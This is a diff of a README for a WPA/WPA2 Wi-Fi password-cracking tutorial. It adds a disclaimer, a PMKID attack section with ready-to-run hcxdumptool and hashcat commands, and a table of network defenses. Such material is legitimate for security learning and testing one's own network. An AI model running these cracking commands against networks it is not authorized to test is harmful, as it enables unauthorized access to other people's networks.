@@ -1,12 +1,43 @@
 # Wi-Fi Cracking
 
-Crack WPA/WPA2 Wi-Fi Routers with Airodump-ng and [Aircrack-ng](http://aircrack-ng.org/)/[Hashcat](http://hashcat.net/). 
+[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
+[![PRs Welcome](https://img.shields.io/badge/PRs-welcome-brightgreen.svg)](CONTRIBUTING.md)
+[![Translations](https://img.shields.io/badge/translations-Chinese-orange.svg)](README.zh.md)
 
-This is a brief walk-through tutorial that illustrates how to crack Wi-Fi networks that are secured using weak passwords. It is not exhaustive, but it should be enough information for you to test your own network's security or break into one nearby. The attack outlined below is entirely passive (listening only, nothing is broadcast from your computer) and it is impossible to detect provided that you don't actually use the password that you crack. An optional active deauthentication attack can be used to speed up the reconnaissance process and is described at the [end of this document](#deauth-attack).
+> Crack WPA/WPA2 Wi-Fi Routers with Airodump-ng and [Aircrack-ng](https://aircrack-ng.org/)/[Hashcat](https://hashcat.net/).
 
-If you are familiar with this process, you can skip the descriptions and jump to a list of the commands used at [the bottom](#list-of-commands). For a variety of suggestions and alternative methods, see the [appendix](appendix.md). [neal1991](https://github.com/neal1991) and [tiiime](https://github.com/tiiime) have also graciously provided translations to [this document](README.zh.md) and the [appendix](appendix.zh.md) in Chinese if you prefer those versions.
+A step-by-step tutorial that illustrates how to crack Wi-Fi networks secured using weak passwords. It is not exhaustive, but it should be enough information for you to test your own network's security. The attack outlined below is entirely passive (listening only, nothing is broadcast from your computer) and it is impossible to detect provided that you don't actually use the password that you crack. An optional active deauthentication attack can be used to speed up the reconnaissance process and is described at the [end of this document](#deauth-attack).
 
-__DISCLAIMER: This software/tutorial is for educational purposes only. It should not be used for illegal activity. The author is not responsible for its use. Don't be a dick.__
+If you are familiar with this process, you can skip the descriptions and jump to a list of the commands used at [the bottom](#list-of-commands). For a variety of suggestions and alternative methods, see the [appendix](appendix.md). Translations are available in [Chinese](README.zh.md) ([appendix](appendix.zh.md)) thanks to [neal1991](https://github.com/neal1991) and [tiiime](https://github.com/tiiime).
+
+---
+
+## Disclaimer
+
+> **This tutorial is for educational purposes and authorized security testing only.**
+>
+> Unauthorized access to computer networks is illegal in most jurisdictions. Only use these techniques on networks you own or have explicit written permission to test. The authors are not responsible for any misuse or damage caused by this tutorial.
+>
+> By using this information, you agree that you are solely responsible for your actions and for complying with all applicable local, state, and federal laws.
+
+---
+
+## Table of Contents
+
+- [Getting Started](#getting-started)
+- [Cracking a Wi-Fi Network](#cracking-a-wi-fi-network)
+  - [Monitor Mode](#monitor-mode)
+  - [Find Your Target](#find-your-target)
+  - [Capture a 4-way Handshake](#capture-a-4-way-handshake)
+  - [Crack the Network Password](#crack-the-network-password)
+- [Deauth Attack](#deauth-attack)
+- [PMKID Attack (Modern Method)](#pmkid-attack-modern-method)
+- [List of Commands](#list-of-commands)
+- [Note on Modern Tools](#note-on-modern-tools)
+- [Defending Your Network](#defending-your-network)
+- [Appendix](#appendix)
+- [Contributing](#contributing)
+- [Attribution](#attribution)
 
 ## Getting Started
 
@@ -244,6 +275,50 @@ cap2hccapx.bin capture/-01.cap capture/-01.hccapx
 HASH_FILE=hackme.hccapx POT_FILE=hackme.pot HASH_TYPE=2500 ./naive-hashcat.sh
 ```
 
+## PMKID Attack (Modern Method)
+
+In 2018, a new attack method was discovered that can crack WPA/WPA2 passwords **without capturing a 4-way handshake**. Instead, it targets the PMKID (Pairwise Master Key Identifier) found in the first EAPOL frame sent by the access point. This is faster and more reliable than waiting for a client to connect.
+
+### Requirements
+
+- [`hcxdumptool`](https://github.com/ZerBea/hcxdumptool) - for capturing PMKID
+- [`hcxpcapngtool`](https://github.com/ZerBea/hcxtools) - for converting captures
+- [`hashcat`](https://hashcat.net/) v6.0+ - for cracking (hash mode 22000)
+
+### Steps
+
+```bash
+# install hcxdumptool and hcxtools
+sudo apt-get install hcxdumptool hcxtools
+
+# capture PMKID from target (replace wlan0 with your interface)
+# this sends a single association request and captures the PMKID response
+sudo hcxdumptool -i wlan0 -o capture.pcapng --active_beacon --enable_status=15
+
+# convert capture to hashcat format
+hcxpcapngtool -o hash.hc22000 capture.pcapng
+
+# crack with hashcat using mode 22000
+hashcat -m 22000 hash.hc22000 rockyou.txt
+```
+
+Not all access points are vulnerable to this attack. If the AP does not send a PMKID in its first EAPOL frame, you will need to fall back to the [4-way handshake method](#capture-a-4-way-handshake).
+
+## Defending Your Network
+
+Understanding these attacks helps you protect your own network. Here are the key defenses:
+
+| Defense | Effectiveness | Notes |
+|---------|:---:|-------|
+| **Use WPA3** | High | Resistant to offline dictionary attacks (SAE handshake) |
+| **Strong password** (12+ random chars) | High | Makes dictionary and brute-force attacks impractical |
+| **Disable WPS** | Medium | WPS PIN attacks can bypass strong passwords |
+| **MAC address filtering** | Low | Easily spoofed, but adds a layer |
+| **Hide SSID** | Low | Easily discovered with monitor mode |
+| **Use 802.11w (PMF)** | Medium | Protects against deauth attacks |
+
+**Minimum recommendation:** Use WPA3 if supported, or WPA2 with a strong random password of at least 12 characters. Disable WPS. Enable Protected Management Frames (802.11w/PMF) if your router supports it.
+
 ## Note on Modern Tools
 
 This tutorial was originally written in 2017 and some of the tools and techniques have evolved:
@@ -264,6 +339,10 @@ The response to this tutorial was so great that I've added suggestions and addit
 - Spoof your MAC address with `macchanger`
 
 A [Chinese version](appendix.zh.md) of the appendix is also available.
+
+## Contributing
+
+Contributions are welcome! Whether it's fixing typos, adding translations, updating outdated information, or suggesting new techniques, please see [CONTRIBUTING.md](CONTRIBUTING.md) for guidelines.
 
 ## Attribution
 
